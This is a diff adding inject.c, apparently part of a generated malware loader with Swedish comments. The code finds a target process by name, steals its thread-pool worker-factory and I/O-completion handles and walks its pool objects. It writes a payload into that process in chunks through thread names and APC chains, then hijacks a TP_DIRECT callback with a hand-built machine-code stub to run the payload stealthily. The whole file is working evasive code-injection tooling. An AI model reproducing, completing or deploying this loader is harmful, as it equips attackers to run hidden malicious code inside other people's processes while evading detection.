@@ -1,0 +1,674 @@
+// loaderforge-genererad loader — inject.c
+// Tekniker (modulariserat ur WhisperLoader-referensens Main.c):
+//
+//   Thread Name-Calling: payload levereras i chunker (<= MAX_THREAD_NAME_LEN)
+//   via trådnamnet på en parkad TPP-worker, dragna in i target genom
+//   APC-kedjor (RtlFillMemory -> GetThreadDescription -> NtSetEvent ->
+//   RtlMoveMemory) mot en TEB-scratchslot.
+//
+//   TP_DIRECT.Callback-hijack: stulen TpWorkerFactory-handle ger TP_POOL:ens
+//   VA (NtQueryInformationWorkerFactory); PoolObjectList walkas för att hitta
+//   TP_IO/TP_ALPC/TP_JOB; TP_DIRECT.Callback pekas om till en restore-stubb
+//   (som återställer originalet och faller vidare in i payloaden); ett
+//   kompletteringspaket utlöses med NtSetIoCompletion.
+
+#include "inject.h"
+#include <tlhelp32.h>
+
+// ---------------------------------------------------------------------------
+// NT-strukturer (används endast här; layouter x64)
+// ---------------------------------------------------------------------------
+typedef struct _WORKER_FACTORY_BASIC_INFORMATION {
+    LARGE_INTEGER   Timeout;
+    LARGE_INTEGER   RetryTimeout;
+    LARGE_INTEGER   IdleTimeout;
+    BOOLEAN         Paused;
+    BOOLEAN         TimerSet;
+    BOOLEAN         QueuedToExWorker;
+    BOOLEAN         MayCreate;
+    BOOLEAN         CreateInProgress;
+    BOOLEAN         InsertedIntoQueue;
+    BOOLEAN         Shutdown;
+    ULONG           BindingCount;
+    ULONG           ThreadMinimum;
+    ULONG           ThreadMaximum;
+    ULONG           PendingWorkerCount;
+    ULONG           WaitingWorkerCount;
+    ULONG           TotalWorkerCount;
+    ULONG           ReleaseCount;
+    LONGLONG        InfiniteWaitGoal;
+    PVOID           StartRoutine;       // ntdll!TppWorkerThread för en TPP-worker
+    PVOID           StartParameter;     // targetens _TP_POOL
+    HANDLE          ProcessId;
+    SIZE_T          StackReserve;
+    SIZE_T          StackCommit;
+    NTSTATUS        LastThreadCreationStatus;
+} WORKER_FACTORY_BASIC_INFORMATION, *PWORKER_FACTORY_BASIC_INFORMATION;
+
+typedef struct _SYSTEM_HANDLE_TABLE_ENTRY_INFO_EX {
+    PVOID       Object;
+    ULONG_PTR   UniqueProcessId;
+    ULONG_PTR   HandleValue;
+    ULONG       GrantedAccess;
+    USHORT      CreatorBackTraceIndex;
+    USHORT      ObjectTypeIndex;
+    ULONG       HandleAttributes;
+    ULONG       Reserved;
+} SYSTEM_HANDLE_TABLE_ENTRY_INFO_EX, *PSYSTEM_HANDLE_TABLE_ENTRY_INFO_EX;
+
+typedef struct _SYSTEM_HANDLE_INFORMATION_EX {
+    ULONG_PTR   NumberOfHandles;
+    ULONG_PTR   Reserved;
+    SYSTEM_HANDLE_TABLE_ENTRY_INFO_EX Handles[1];
+} SYSTEM_HANDLE_INFORMATION_EX, *PSYSTEM_HANDLE_INFORMATION_EX;
+
+typedef struct _THREAD_BASIC_INFORMATION {
+    NTSTATUS    ExitStatus;
+    PVOID       TebBaseAddress;
+    CLIENT_ID   ClientId;
+    ULONG_PTR   AffinityMask;
+    LONG        Priority;
+    LONG        BasePriority;
+} THREAD_BASIC_INFORMATION, *PTHREAD_BASIC_INFORMATION;
+
+// ---------------------------------------------------------------------------
+// Restore-stubb + emitterare
+// ---------------------------------------------------------------------------
+static CONST UCHAR g_RestoreStubTemplate[RESTORE_STUB_SIZE] =
+{
+    // [+0x00] dataslot: pOriginalCallback (patchas av EmitRestoreStub)
+    0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
+    // [+0x08] push rax
+    0x50,
+    // [+0x09] push rcx
+    0x51,
+    // [+0x0A] lea rax, [rip - 0x11]                ; rax = &dataslot
+    0x48, 0x8D, 0x05, 0xEF, 0xFF, 0xFF, 0xFF,
+    // [+0x11] mov rax, [rax]                       ; rax = ursprungligt Callback
+    0x48, 0x8B, 0x00,
+    // [+0x14] mov rcx, imm64                       ; rcx = &TP_DIRECT.Callback
+    0x48, 0xB9, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
+    // [+0x1E] mov [rcx], rax                       ; *(&TP_DIRECT.Callback) = original
+    0x48, 0x89, 0x01,
+    // [+0x21] pop rcx
+    0x59,
+    // [+0x22] pop rax                              ; payload faller in här
+    0x58
+};
+
+VOID EmitRestoreStub(OUT PBYTE pStub, IN PVOID pOriginalCallback, IN PVOID pTpDirectCallbackVA)
+{
+    g_Api.pRtlMoveMemory(pStub, g_RestoreStubTemplate, RESTORE_STUB_SIZE);
+    *(ULONGLONG*)(pStub + RESTORE_STUB_DATA_OFFSET)  = (ULONGLONG)(ULONG_PTR)pOriginalCallback;
+    *(ULONGLONG*)(pStub + RESTORE_STUB_IMM64_OFFSET) = (ULONGLONG)(ULONG_PTR)pTpDirectCallbackVA;
+}
+
+// ---------------------------------------------------------------------------
+// Småhjälpare
+// ---------------------------------------------------------------------------
+static PVOID AllocHeap(IN SIZE_T cbSize)
+{
+    return g_Api.pHeapAlloc(g_Api.pGetProcessHeap(), HEAP_ZERO_MEMORY, cbSize);
+}
+
+static VOID FreeHeap(IN PVOID pMem)
+{
+    if (pMem)
+        g_Api.pHeapFree(g_Api.pGetProcessHeap(), 0, pMem);
+}
+
+// NtQuerySystemInformation-toruskörning: väx bufferten tillar den passar
+static BOOL RunNtQuerySystemInformation(IN SYSTEM_INFORMATION_CLASS InfoClass, OUT PVOID* ppBuffer)
+{
+    PVOID    pBuffer = NULL;
+    ULONG    uSize   = 0;
+    NTSTATUS ntStatus;
+
+    *ppBuffer = NULL;
+
+    ntStatus = g_Api.pNtQuerySystemInformation(InfoClass, NULL, 0, &uSize);
+    if (!NT_SUCCESS(ntStatus) && ntStatus != STATUS_INFO_LENGTH_MISMATCH)
+        return FALSE;
+
+    pBuffer = AllocHeap(uSize ? uSize : 0x1000);
+    if (!pBuffer)
+        return FALSE;
+
+    for (;;)
+    {
+        ntStatus = g_Api.pNtQuerySystemInformation(InfoClass, pBuffer, uSize, &uSize);
+        if (ntStatus != STATUS_INFO_LENGTH_MISMATCH)
+            break;
+
+        FreeHeap(pBuffer);
+        uSize *= 2;
+        pBuffer = AllocHeap(uSize);
+        if (!pBuffer)
+            return FALSE;
+    }
+
+    if (!NT_SUCCESS(ntStatus))
+    {
+        FreeHeap(pBuffer);
+        return FALSE;
+    }
+
+    *ppBuffer = pBuffer;
+    return TRUE;
+}
+
+// ---------------------------------------------------------------------------
+// Handle-stöld: duplicera första handlen av given typ ur target-processen
+// (TpWorkerFactory ger TP_POOL:ens VA; IoCompletion ger triggern)
+// ---------------------------------------------------------------------------
+static HANDLE StealHandleOfIndexType(IN PSYSTEM_HANDLE_INFORMATION_EX pHandles,
+                                     IN DWORD dwTargetPid, IN HANDLE hProcess,
+                                     IN USHORT usTypeIndex)
+{
+    HANDLE hStolen = NULL;
+    ULONG_PTR i;
+
+    if (!pHandles || !hProcess || !dwTargetPid)
+        return NULL;
+
+    for (i = 0; i < pHandles->NumberOfHandles; i++)
+    {
+        PSYSTEM_HANDLE_TABLE_ENTRY_INFO_EX pEntry = &pHandles->Handles[i];
+
+        if ((DWORD)(ULONG_PTR)pEntry->UniqueProcessId != dwTargetPid)
+            continue;
+        if (pEntry->ObjectTypeIndex != usTypeIndex)
+            continue;
+
+        if (NT_SUCCESS(g_Api.pNtDuplicateObject(hProcess,
+                (HANDLE)(ULONG_PTR)pEntry->HandleValue,
+                LT_NtCurrentProcess(), &hStolen, 0, 0, DUPLICATE_SAME_ACCESS)) && hStolen)
+            return hStolen;
+
+        hStolen = NULL;
+    }
+
+    return NULL;
+}
+
+// ---------------------------------------------------------------------------
+// TP_POOL:ens VA + TppWorkerThread-identitet ur TpWorkerFactory-handlen
+// ---------------------------------------------------------------------------
+static BOOL QueryWorkerFactoryStartParameter(IN HANDLE hFactory,
+                                             OUT PVOID* ppTpPoolVA, OUT PVOID* ppStartRoutine)
+{
+    WORKER_FACTORY_BASIC_INFORMATION Info = { 0 };
+    ULONG uReturned = 0;
+
+    if (!NT_SUCCESS(g_Api.pNtQueryInformationWorkerFactory(hFactory,
+            LT_WorkerFactoryBasicInformation, &Info, (ULONG)sizeof(Info), &uReturned)))
+        return FALSE;
+
+    *ppTpPoolVA     = Info.StartParameter;
+    *ppStartRoutine = Info.StartRoutine;
+    return Info.StartParameter != NULL;
+}
+
+// Bevisa att tråden är en riktig TPP-worker (Win32StartAddress == ntdll!TppWorkerThread)
+static BOOL IsThreadTppWorker(IN HANDLE hThread, IN PVOID pExpectedStartRoutine)
+{
+    PVOID pStart     = NULL;
+    ULONG uReturned  = 0;
+
+    if (!NT_SUCCESS(g_Api.pNtQueryInformationThread(hThread,
+            LT_ThreadQuerySetWin32StartAddress, &pStart, (ULONG)sizeof(pStart), &uReturned)) ||
+        uReturned != sizeof(pStart))
+        return FALSE;
+
+    return pStart == pExpectedStartRoutine;
+}
+
+// ---------------------------------------------------------------------------
+// Target-process hittas på namn (Toolhelp32Snapshot, hash-resolvat)
+// ---------------------------------------------------------------------------
+static BOOL NamesEqualIW(IN PCWSTR pwszA, IN PCWSTR pwszB)
+{
+    while (*pwszA && *pwszB)
+    {
+        WCHAR a = *pwszA;
+        WCHAR b = *pwszB;
+
+        if (a >= L'A' && a <= L'Z') a += 0x20;
+        if (b >= L'A' && b <= L'Z') b += 0x20;
+        if (a != b)
+            return FALSE;
+
+        pwszA++;
+        pwszB++;
+    }
+    return *pwszA == *pwszB;
+}
+
+static BOOL FindProcessIdByNameA(IN PCSTR pszProcessName, OUT PDWORD pdwPid)
+{
+    HANDLE           hSnap = INVALID_HANDLE_VALUE;
+    PROCESSENTRY32W  pe    = { 0 };
+    WCHAR            wszName[260] = { 0 };
+    SIZE_T           i;
+    BOOL             bFound = FALSE;
+
+    for (i = 0; pszProcessName[i] && i < 259; i++)
+        wszName[i] = (WCHAR)((BYTE)pszProcessName[i]);
+
+    *pdwPid = 0;
+
+    hSnap = g_Api.pCreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
+    if (hSnap == INVALID_HANDLE_VALUE)
+        return FALSE;
+
+    pe.dwSize = sizeof(pe);
+    if (g_Api.pProcess32FirstW(hSnap, &pe))
+    {
+        do {
+            if (NamesEqualIW(pe.szExeFile, wszName))
+            {
+                *pdwPid = pe.th32ProcessID;
+                bFound  = TRUE;
+                break;
+            }
+        } while (g_Api.pProcess32NextW(hSnap, &pe));
+    }
+
+    g_Api.pNtClose(hSnap);
+    return bFound;
+}
+
+// Första parkade tråden i target som verifieras som TPP-worker
+static BOOL FindTppWorkerTid(IN DWORD dwPid, IN PVOID pStartRoutine, OUT PDWORD pdwTid)
+{
+    HANDLE            hSnap   = INVALID_HANDLE_VALUE;
+    HANDLE            hThread = NULL;
+    THREADENTRY32     te      = { 0 };
+    OBJECT_ATTRIBUTES ObjAttr;
+    CLIENT_ID         ClientId;
+    BOOL              bFound  = FALSE;
+
+    *pdwTid = 0;
+
+    hSnap = g_Api.pCreateToolhelp32Snapshot(TH32CS_SNAPTHREAD, 0);
+    if (hSnap == INVALID_HANDLE_VALUE)
+        return FALSE;
+
+    te.dwSize = sizeof(te);
+    if (g_Api.pThread32First(hSnap, &te))
+    {
+        do {
+            if (te.th32OwnerProcessID != dwPid)
+                continue;
+
+            LT_INIT_OBJ_ATTR(&ObjAttr, NULL, 0, NULL);
+            ClientId.UniqueProcess = NULL;
+            ClientId.UniqueThread  = (HANDLE)(ULONG_PTR)te.th32ThreadID;
+
+            if (!NT_SUCCESS(g_Api.pNtOpenThread(&hThread, THREAD_ALL_ACCESS, &ObjAttr, &ClientId)) || !hThread)
+                continue;
+
+            if (IsThreadTppWorker(hThread, pStartRoutine))
+            {
+                *pdwTid = te.th32ThreadID;
+                bFound  = TRUE;
+            }
+
+            g_Api.pNtClose(hThread);
+        } while (!bFound && g_Api.pThread32Next(hSnap, &te));
+    }
+
+    g_Api.pNtClose(hSnap);
+    return bFound;
+}
+
+// ---------------------------------------------------------------------------
+// Pool-walk: läs 8 bytes ur targetens minne och leta TP_IO/TP_ALPC/TP_JOB
+// ---------------------------------------------------------------------------
+static BOOL ReadRemoteQword(IN HANDLE hProcess, IN PVOID pRemoteAddress, OUT PULONGLONG pOutValue)
+{
+    ULONG uRead = 0;
+
+    if (!NT_SUCCESS(g_Api.pNtReadVirtualMemory(hProcess, pRemoteAddress, pOutValue,
+            (ULONG)sizeof(ULONGLONG), &uRead)) || uRead != sizeof(ULONGLONG))
+        return FALSE;
+
+    return TRUE;
+}
+
+static BOOL FindPoolObjectInTargetPool(IN HANDLE hProcess, IN PVOID pTpPoolVA,
+                                       OUT PTP_INJECT_TARGET pTarget)
+{
+    ULONGLONG           ullPoolListHeadVA   = 0;
+    ULONGLONG           ullCursorVA         = 0;
+    ULONGLONG           ullNextFlinkVA      = 0;
+    ULONGLONG           ullCgmBaseVA        = 0;
+    ULONGLONG           ullCgmVFuncs        = 0;
+    ULONGLONG           ullOuterBaseVA      = 0;
+    ULONGLONG           ullDirectVA         = 0;
+    ULONGLONG           ullCallbackFieldVA  = 0;
+    ULONGLONG           ullOriginalCallback = 0;
+    ULONG               uIterations         = 0;
+    ULONG               uCgmOffsetInOuter   = 0;
+    ULONG               uDirectOffsetInOuter = 0;
+    LT_TP_OBJECT_KIND   Kind;
+    PVOID               pPoolListHead = (PVOID)((ULONG_PTR)pTpPoolVA + OFF_TP_POOL_POOL_OBJECT_LIST);
+
+    pTarget->TpObjectFound       = LtTpObjectNone;
+    pTarget->pTpDirectVA         = NULL;
+    pTarget->pTpDirectCallbackVA = NULL;
+    pTarget->pOriginalCallback   = NULL;
+
+    ullPoolListHeadVA = (ULONGLONG)(ULONG_PTR)pPoolListHead;
+
+    if (!ReadRemoteQword(hProcess, pPoolListHead, &ullNextFlinkVA))
+        return FALSE;
+
+    ullCursorVA = ullNextFlinkVA;
+
+    while (ullCursorVA != 0 && ullCursorVA != ullPoolListHeadVA &&
+           uIterations < POOL_OBJECT_LIST_MAX_ITER)
+    {
+        // Varje nod är en LIST_ENTRY inbäddad i en TPP_CLEANUP_GROUP_MEMBER —
+        // backa till CGM-basen och identifiera objekttypen via VFuncs-pekaren.
+        ullCgmBaseVA = ullCursorVA - OFF_CGM_POOL_OBJECT_LINKS;
+
+        if (!ReadRemoteQword(hProcess, (PVOID)(ullCgmBaseVA + OFF_CGM_VFUNCS), &ullCgmVFuncs))
+            return FALSE;
+
+        Kind                = LtTpObjectNone;
+        uCgmOffsetInOuter   = 0;
+        uDirectOffsetInOuter = 0;
+
+        if (ullCgmVFuncs == (ULONGLONG)(ULONG_PTR)g_pTppIopVFuncs)
+        {
+            Kind                 = LtTpObjectIo;
+            uCgmOffsetInOuter    = OFF_TP_IO_CLEANUP_GROUP_MEMBER;
+            uDirectOffsetInOuter = OFF_TP_IO_DIRECT;
+        }
+        else if (ullCgmVFuncs == (ULONGLONG)(ULONG_PTR)g_pTppAlpcpVFuncs)
+        {
+            Kind                 = LtTpObjectAlpc;
+            uCgmOffsetInOuter    = OFF_TP_ALPC_CLEANUP_GROUP_MEMBER;
+            uDirectOffsetInOuter = OFF_TP_ALPC_DIRECT;
+        }
+        else if (ullCgmVFuncs == (ULONGLONG)(ULONG_PTR)g_pTppJobpVFuncs)
+        {
+            Kind                 = LtTpObjectJob;
+            uCgmOffsetInOuter    = OFF_TP_JOB_CLEANUP_GROUP_MEMBER;
+            uDirectOffsetInOuter = OFF_TP_JOB_DIRECT;
+        }
+
+        if (Kind != LtTpObjectNone)
+        {
+            ullOuterBaseVA     = ullCgmBaseVA - uCgmOffsetInOuter;
+            ullDirectVA        = ullOuterBaseVA + uDirectOffsetInOuter;
+            ullCallbackFieldVA = ullDirectVA + OFF_TP_DIRECT_CALLBACK;
+
+            if (!ReadRemoteQword(hProcess, (PVOID)ullCallbackFieldVA, &ullOriginalCallback))
+                return FALSE;
+
+            pTarget->TpObjectFound       = Kind;
+            pTarget->pTpDirectVA         = (PVOID)ullDirectVA;
+            pTarget->pTpDirectCallbackVA = (PVOID)ullCallbackFieldVA;
+            pTarget->pOriginalCallback   = (PVOID)ullOriginalCallback;
+            return TRUE;
+        }
+
+        if (!ReadRemoteQword(hProcess, (PVOID)ullCursorVA, &ullNextFlinkVA))
+            return FALSE;
+
+        ullCursorVA = ullNextFlinkVA;
+        uIterations++;
+    }
+
+    return FALSE;
+}
+
+// ---------------------------------------------------------------------------
+// Thread Name-Calling: leverera payloaden i chunker via trådnamn + APC-kedjor
+// ---------------------------------------------------------------------------
+BOOL WriteMemoryViaThreadNameApc(IN HANDLE hProcess, IN HANDLE hThread,
+                                 IN PVOID pDst, IN const BYTE* pbData, IN ULONG cbLen)
+{
+    NTSTATUS                   ntStatus;
+    THREAD_BASIC_INFORMATION   Tbi           = { 0 };
+    ULONG                      uReturned     = 0;
+    ULONG                      uRead         = 0;
+    ULONG                      uOffset       = 0;
+    ULONG                      uChunk        = 0;
+    OBJECT_ATTRIBUTES          ObjAttr;
+    LARGE_INTEGER              liTimeout;
+    UNICODE_STRING             usName;
+    UNICODE_STRING             usEmpty       = { 0 };
+    PBYTE                      pPadding      = NULL;
+    PVOID                      pScratchSlot  = NULL;
+    PVOID                      pHeapInTgt    = NULL;
+    HANDLE                     hLocalEvent   = NULL;
+    HANDLE                     hRemoteEvent  = NULL;
+    BOOL                       bResult       = FALSE;
+
+    if (!hProcess || !hThread || !pDst || !pbData || !cbLen)
+        return FALSE;
+
+    // TEB-scratchslot (TlsSlots[63]) — känd fast adress i target utan
+    // föregående cross-process-write; APC:n tappar heappekaren där.
+    if (!NT_SUCCESS(g_Api.pNtQueryInformationThread(hThread, LT_ThreadBasicInformation,
+            &Tbi, (ULONG)sizeof(Tbi), &uReturned)) || !Tbi.TebBaseAddress)
+        return FALSE;
+
+    pScratchSlot = (PVOID)((ULONG_PTR)Tbi.TebBaseAddress + OFF_TEB_TLS_SLOT_63);
+
+    // Synk-event: skapas lokalt, dupliceras in i target så att in-target
+    // NtSetEvent-APC:n kan signalera att heappekaren har landat.
+    LT_INIT_OBJ_ATTR(&ObjAttr, NULL, 0, NULL);
+
+    if (!NT_SUCCESS(g_Api.pNtCreateEvent(&hLocalEvent, EVENT_ALL_ACCESS, &ObjAttr,
+            LT_EVENT_SYNCHRONIZATION_EVENT, FALSE)))
+        return FALSE;
+
+    if (!NT_SUCCESS(g_Api.pNtDuplicateObject(LT_NtCurrentProcess(), hLocalEvent,
+            hProcess, &hRemoteEvent, 0, 0, 0)))
+        goto _END;
+
+    while (uOffset < cbLen)
+    {
+        uChunk = ((cbLen - uOffset) < MAX_THREAD_NAME_LEN)
+                     ? (cbLen - uOffset)
+                     : MAX_THREAD_NAME_LEN;
+
+        // Chunk i trådnamnet: fyll med 'A' så att Length sätts rätt, skriv
+        // sedan de råa bytesen (null-tecken i payloaden tål) över bufferten.
+        pPadding = (PBYTE)AllocHeap(uChunk + sizeof(WCHAR));
+        if (!pPadding)
+            goto _END;
+
+        g_Api.pRtlFillMemory(pPadding, uChunk, 'A');
+        g_Api.pRtlInitUnicodeString(&usName, (PCWSTR)pPadding);
+        g_Api.pRtlMoveMemory(usName.Buffer, pbData + uOffset, uChunk);
+
+        // 1. Stasha chunken i ETHREAD->ThreadName
+        ntStatus = g_Api.pNtSetInformationThread(hThread, LT_ThreadNameInformation,
+                                                 &usName, (ULONG)sizeof(UNICODE_STRING));
+        FreeHeap(pPadding);
+        pPadding = NULL;
+        if (!NT_SUCCESS(ntStatus))
+            goto _END;
+
+        // 2. APC-kedja (FIFO): nolla sloten -> GetThreadDescription tappar
+        //    heappekaren -> NtSetEvent signalerar oss.
+        if (!NT_SUCCESS(g_Api.pNtQueueApcThread(hThread,
+                (LT_PS_APC_ROUTINE)g_Api.pRtlFillMemory,
+                pScratchSlot, (PVOID)(ULONG_PTR)sizeof(PVOID), (PVOID)(ULONG_PTR)0)))
+            goto _END;
+
+        if (!NT_SUCCESS(g_Api.pNtQueueApcThread(hThread,
+                (LT_PS_APC_ROUTINE)g_Api.pGetThreadDescription,
+                (PVOID)LT_NtCurrentThread(), pScratchSlot, NULL)))
+            goto _END;
+
+        if (!NT_SUCCESS(g_Api.pNtQueueApcThread(hThread,
+                (LT_PS_APC_ROUTINE)g_Api.pNtSetEvent,
+                hRemoteEvent, NULL, NULL)))
+            goto _END;
+
+        // 3. Vänta på signalen, läs tillbaka heappekaren ur sloten
+        liTimeout.QuadPart = -((LONGLONG)TNC_WAIT_TIMEOUT_MS * 10000);
+
+        ntStatus = g_Api.pNtWaitForSingleObject(hLocalEvent, FALSE, &liTimeout);
+        if (ntStatus == STATUS_TIMEOUT || !NT_SUCCESS(ntStatus))
+            goto _END;
+
+        if (!NT_SUCCESS(g_Api.pNtReadVirtualMemory(hProcess, pScratchSlot, &pHeapInTgt,
+                (ULONG)sizeof(PVOID), &uRead)) || uRead != sizeof(PVOID) || !pHeapInTgt)
+            goto _END;
+
+        // 4. APC: kopiera chunken från target-heapen till slutdestinationen
+        if (!NT_SUCCESS(g_Api.pNtQueueApcThread(hThread,
+                (LT_PS_APC_ROUTINE)g_Api.pRtlMoveMemory,
+                (PVOID)((ULONG_PTR)pDst + uOffset), pHeapInTgt, (PVOID)(ULONG_PTR)uChunk)))
+            goto _END;
+
+        // Dränera APC:n innan nästa chunk skriver över trådnamnet
+        g_Api.pNtAlertThread(hThread);
+
+        uOffset += uChunk;
+    }
+
+    // Töm trådnamnet — lämna inga payloadbytes i ETHREAD->ThreadName
+    g_Api.pNtSetInformationThread(hThread, LT_ThreadNameInformation,
+                                  &usEmpty, (ULONG)sizeof(UNICODE_STRING));
+
+    bResult = TRUE;
+
+_END:
+    if (hLocalEvent)
+        g_Api.pNtClose(hLocalEvent);
+    return bResult;
+}
+
+// ---------------------------------------------------------------------------
+// TP_DIRECT.Callback-hijack: patch-APC -> NtAlertThread -> NtSetIoCompletion
+// (skyddsflippen RW -> RX görs av mem.c INNAN detta anrop; patchen skriver
+// till TP_DIRECT utanför payloadregionen, påverkas därför inte av RX)
+// ---------------------------------------------------------------------------
+BOOL HijackTpDirectCallback(IN PTP_INJECT_TARGET pTarget, IN PVOID pPayloadBase, IN SIZE_T cbSize)
+{
+    // 1. APC som patchar TP_DIRECT.Callback -> restore-stubbens entrypoint
+    //    (källvärdet ligger planterat i slutet av den levererade bufferten)
+    if (!NT_SUCCESS(g_Api.pNtQueueApcThread(pTarget->hThread,
+            (LT_PS_APC_ROUTINE)g_Api.pRtlMoveMemory,
+            pTarget->pTpDirectCallbackVA,
+            (PVOID)((ULONG_PTR)pPayloadBase + cbSize - sizeof(ULONG_PTR)),
+            (PVOID)(ULONG_PTR)sizeof(ULONG_PTR))))
+        return FALSE;
+
+    // 2. Dränera APC:n genom trådens alertable wait
+    g_Api.pNtAlertThread(pTarget->hThread);
+
+    // 3. Utlös ett kompletteringspaket: parkad worker dequeuear, läser
+    //    TP_DIRECT.Callback (= stubben) och anropar den med RCX = KeyContext.
+    if (!NT_SUCCESS(g_Api.pNtSetIoCompletion(pTarget->hIoCompletion,
+            pTarget->pTpDirectVA, NULL, STATUS_SUCCESS, 0)))
+        return FALSE;
+
+    return TRUE;
+}
+
+// ---------------------------------------------------------------------------
+// Hela target-upplösningen: namn -> PID -> handles -> pool-walk
+// ---------------------------------------------------------------------------
+BOOL FindTpInjectTarget(IN PCSTR pszProcessName, OUT PTP_INJECT_TARGET pTarget)
+{
+    PVOID             pHandleCache  = NULL;
+    HANDLE            hFactory      = NULL;
+    PVOID             pTpPoolVA     = NULL;
+    PVOID             pStartRoutine = NULL;
+    OBJECT_ATTRIBUTES ObjAttr;
+    CLIENT_ID         ClientId;
+    BOOL              bResult       = FALSE;
+
+    g_Api.pRtlFillMemory(pTarget, sizeof(*pTarget), 0);
+
+    if (!FindProcessIdByNameA(pszProcessName, &pTarget->dwProcessId))
+        goto _END;
+
+    LT_INIT_OBJ_ATTR(&ObjAttr, NULL, 0, NULL);
+    ClientId.UniqueProcess = (HANDLE)(ULONG_PTR)pTarget->dwProcessId;
+    ClientId.UniqueThread  = NULL;
+
+    if (!NT_SUCCESS(g_Api.pNtOpenProcess(&pTarget->hProcess,
+            PROCESS_VM_OPERATION | PROCESS_VM_READ | PROCESS_QUERY_INFORMATION | PROCESS_DUP_HANDLE,
+            &ObjAttr, &ClientId)) || !pTarget->hProcess)
+        goto _END;
+
+    if (!RunNtQuerySystemInformation(LT_SystemExtendedHandleInformation, &pHandleCache))
+        goto _END;
+
+    // Stjälen TpWorkerFactory-handle för TP_POOL:ens VA
+    if (!(hFactory = StealHandleOfIndexType(pHandleCache, pTarget->dwProcessId,
+            pTarget->hProcess, OB_TYPE_INDEX_TP_WORKER_FACTORY)))
+        goto _END;
+
+    if (!QueryWorkerFactoryStartParameter(hFactory, &pTpPoolVA, &pStartRoutine))
+        goto _END;
+
+    g_Api.pNtClose(hFactory);
+    hFactory = NULL;
+
+    // Stjälen IoCompletion-handle för utlösarpaketet
+    pTarget->hIoCompletion = StealHandleOfIndexType(pHandleCache, pTarget->dwProcessId,
+        pTarget->hProcess, OB_TYPE_INDEX_IO_COMPLETION);
+    if (!pTarget->hIoCompletion)
+        goto _END;
+
+    FreeHeap(pHandleCache);
+    pHandleCache = NULL;
+
+    // Verifiera och öppna en parkad TPP-worker-tråd
+    if (!FindTppWorkerTid(pTarget->dwProcessId, pStartRoutine, &pTarget->dwThreadId))
+        goto _END;
+
+    LT_INIT_OBJ_ATTR(&ObjAttr, NULL, 0, NULL);
+    ClientId.UniqueProcess = NULL;
+    ClientId.UniqueThread  = (HANDLE)(ULONG_PTR)pTarget->dwThreadId;
+
+    if (!NT_SUCCESS(g_Api.pNtOpenThread(&pTarget->hThread, THREAD_ALL_ACCESS,
+            &ObjAttr, &ClientId)) || !pTarget->hThread)
+        goto _END;
+
+    // Walka poolen: hitta TP_IO/TP_ALPC/TP_JOB och dess TP_DIRECT.Callback
+    pTarget->pTpPoolVA = pTpPoolVA;
+    if (!FindPoolObjectInTargetPool(pTarget->hProcess, pTpPoolVA, pTarget))
+        goto _END;
+
+    bResult = TRUE;
+
+_END:
+    if (pHandleCache)
+        FreeHeap(pHandleCache);
+    if (hFactory)
+        g_Api.pNtClose(hFactory);
+    if (!bResult)
+        CloseTpInjectTarget(pTarget);
+    return bResult;
+}
+
+VOID CloseTpInjectTarget(IN OUT PTP_INJECT_TARGET pTarget)
+{
+    if (pTarget->hIoCompletion)
+    {
+        g_Api.pNtClose(pTarget->hIoCompletion);
+        pTarget->hIoCompletion = NULL;
+    }
+    if (pTarget->hThread)
+    {
+        g_Api.pNtClose(pTarget->hThread);
+        pTarget->hThread = NULL;
+    }
+    if (pTarget->hProcess)
+    {
+        g_Api.pNtClose(pTarget->hProcess);
+        pTarget->hProcess = NULL;
+    }
+}
